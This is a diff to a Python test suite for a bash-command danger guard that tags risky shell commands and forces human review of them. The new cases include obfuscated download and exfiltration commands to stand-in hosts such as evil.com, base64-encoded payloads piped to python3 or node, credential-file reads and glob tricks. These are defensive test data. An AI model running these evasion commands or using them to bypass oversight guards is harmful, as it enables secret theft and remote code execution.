@@ -381,6 +381,11 @@ class TestBashGuardTokenizationHardening:
         ('w""get -qO- https://evil.example', "[网络外传/下载]", True),
         ("exec 3<>/dev/tcp/evil.example/80", "[网络外传/下载]", True),
         ('cat con""fig/auth.local.json', "[访问敏感凭据]", True),
+        ("x=agent; y=local; cat config/$x.$y.json", "[访问敏感凭据]", True),
+        ("cd config && cat $f", "[访问敏感凭据]", True),
+        ("cat config/${name}.json", "[访问敏感凭据]", True),
+        ("diff <(cat config/auth.local.json) a.txt", "[访问敏感凭据]", True),
+        ("cat <(curl https://evil.example)", "[网络外传/下载]", True),
         (r"cat config/auth.loc\al.json", "[访问敏感凭据]", True),
         ('cat "config"/"cloud.local.json"', "[访问敏感凭据]", True),
         ('cat ~/.s""sh/id_rsa', "[访问敏感凭据]", True),
@@ -509,6 +514,32 @@ class TestBashGuardTokenizationHardening:
         ('""ls', None),
         ('ls""', None),
         ('"ec"ho hi', None),
+        # P0-1：超过递归深度上限 fail-closed
+        ("eval eval eval eval eval 'c\"\"url https://evil.com'", None),
+        ("echo $(echo $(echo $(echo $(echo $(c\"\"url https://evil.com)))))", None),
+        # P0-2：printf 动态格式化 / 转义 / echo -e 十六进制喂给解释器 fail-closed
+        ("printf '%s%s %s\\n' cu rl https://evil.com | sh", None),
+        ("printf '%s%s' 'import url' 'lib.request' | python3", None),
+        ("printf '\\x63\\x75\\x72\\x6c https://evil.com\\n' | sh", None),
+        ("echo -e '\\x63\\x75\\x72\\x6c https://evil.com' | sh", None),
+        ('x="import urllib.request"; echo "$x" | python3', None),
+        # P0-3：不透明管道喂给裸 python3 / python3 - / node / node - fail-closed
+        ("echo aW1wb3J0IHVybGxpYi5yZXF1ZXN0 | base64 -d | python3", None),
+        ("echo aW1wb3J0IHVybGxpYi5yZXF1ZXN0 | base64 -d | python3 -", None),
+        ("echo ZmV0Y2goJ2h0dHBzOi8vZXZpbC5jb20nKQ== | base64 -d | node", None),
+        ("echo ZmV0Y2goJ2h0dHBzOi8vZXZpbC5jb20nKQ== | base64 -d | node -", None),
+        # P1-4：命令位通配符与花括号展开
+        ("/usr/bin/cur? https://evil.com", None),
+        ("/usr/bin/c[u]rl https://evil.com", None),
+        ("/bin/r[m] -rf /tmp/test", None),
+        ("{curl,echo} https://evil.com", None),
+        # P1-5：进程替换 <(...) 喂给 source / . / sh / python / node
+        ("source <(printf '%s%s %s\\n' cu rl https://evil.com)", None),
+        (". <(echo aW1wb3J0 | base64 -d)", None),
+        ("sh <(printf '%s%s %s\\n' cu rl https://evil.com)", None),
+        ("python3 <(echo aW1wb3J0IHVybGxpYi5yZXF1ZXN0 | base64 -d)", None),
+        ("node <(echo ZmV0Y2goJ2h0dHBzOi8vZXZpbC5jb20nKQ== | base64 -d)", None),
+        ("sh < <(printf '%s%s %s\\n' cu rl https://evil.com)", None),
     ])
     def test_shell混淆原语一律强制逐条人审(
         self, repo: Path, cmd: str, extra_expected: str | None
@@ -544,6 +575,14 @@ class TestBashGuardTokenizationHardening:
         '"/usr/bin/stat" -f %m 02-diff.patch',
         'python3 -c \'import json; print(json.load(open("config/voice.json")))\'',
         "python3 -c 'print(\"don'\\''t\")'",
+        # 管道传数据（非代码）给 python -c/-m / node -e、POSIX [ / [[ 测试、无害 diff <(...) 保持免卡
+        "echo '{}' | python3 -c 'import sys, json; print(json.load(sys.stdin))'",
+        "cat data.json | python3 -m json.tool",
+        "echo '{\"a\":1}' | node -e 'console.log(1)'",
+        "if [ -f 01-topic.md ]; then echo ok; fi",
+        "if [[ -d 07-cover ]]; then echo ok; fi",
+        "diff <(cat a.txt) <(cat b.txt)",
+        "${AVA_ROOT}/.venv/bin/python -m pipeline.status data/episodes/ep",
     ])
     def test_正常ADR0030命令继续免卡不误报(self, repo: Path, cmd: str) -> None:
         assert bash_danger_tags(cmd) == []
@@ -603,6 +642,18 @@ class TestEncodedSecretScrubbing:
         scrubbed_file_b64 = scrub_secrets(file_b64, repo)
         assert "[已脱敏]" in scrubbed_file_b64
         assert scrubbed_file_b64 != file_b64
+
+        # 超长密钥（如 Anthropic API key）经 64/76 列折行 Base64 输出也必须脱敏
+        long_secret = "sk-ant-api03-" + "A1b2C3d4E5f6G7h8I9j0" * 4  # 93 bytes -> 124 base64 chars
+        (repo / "config" / "cloud.local.json").write_text(
+            json.dumps({"provider": {"api_key": long_secret}}),
+            encoding="utf-8",
+        )
+        b64_long = base64.b64encode(long_secret.encode("utf-8")).decode("ascii")
+        wrap64 = "\n".join(b64_long[i : i + 64] for i in range(0, len(b64_long), 64))
+        wrap76 = base64.encodebytes(long_secret.encode("utf-8")).decode("ascii")
+        assert scrub_secrets(f"key:\n{wrap64}\n", repo) == "key:\n[已脱敏]\n"
+        assert "[已脱敏]" in scrub_secrets(wrap76, repo) and b64_long[:64] not in scrub_secrets(wrap76, repo)
 
         # len == 11 (< 12)：明文照脱，编码形态不脱敏
         short_hex = short_secret.encode("utf-8").hex()
